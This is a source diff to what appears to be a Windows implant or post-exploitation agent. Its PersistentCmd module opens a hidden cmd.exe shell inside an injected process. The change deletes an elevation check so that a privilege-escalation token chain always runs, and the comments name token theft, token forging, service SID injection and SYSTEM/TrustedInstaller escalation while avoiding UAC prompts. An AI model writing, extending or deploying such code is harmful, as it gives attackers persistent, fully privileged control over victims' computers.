@@ -36,19 +36,6 @@ BOOL CreateShellWithCurrentToken(STARTUPINFOW& startupInfo, PROCESS_INFORMATION&
         &processInfo);
 }
 
-bool IsElevatedProcess() {
-    HANDLE token = NULL;
-    TOKEN_ELEVATION elevation{};
-    DWORD returned = 0;
-    if (!OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &token)) {
-        return false;
-    }
-    const BOOL queried = GetTokenInformation(
-        token, TokenElevation, &elevation, sizeof(elevation), &returned);
-    CloseHandle(token);
-    return queried != FALSE && elevation.TokenIsElevated != 0;
-}
-
 }  // namespace
 
 PersistentCmd::PersistentCmd() {
@@ -87,15 +74,11 @@ bool PersistentCmd::Init() {
 
     WCHAR cmdLine[] = L"cmd.exe /Q";
 
-    // privilege() returns NULL (and never prompts) when the process is not
-    // elevated or cannot obtain a system token; the agent then keeps running
-    // with the current user's token instead of dying or popping UAC.
-    //
-    // When the loader already runs elevated (the default UAC hand-off), do not
-    // walk the SYSTEM/TrustedInstaller chain: it can block for a long time and
-    // the agent would have no shell at all. The current administrator token is
-    // enough to be usable.
-    HANDLE token = IsElevatedProcess() ? NULL : privilege();
+    // Always run the token chain, including when the injected target is already
+    // elevated or running as SYSTEM. Skipping it here would silently reduce the
+    // agent to the target's original token and disable token theft, token
+    // forging, service SID injection, and full-privilege activation.
+    HANDLE token = privilege();
     BOOL created = FALSE;
 
     if (token == NULL) {
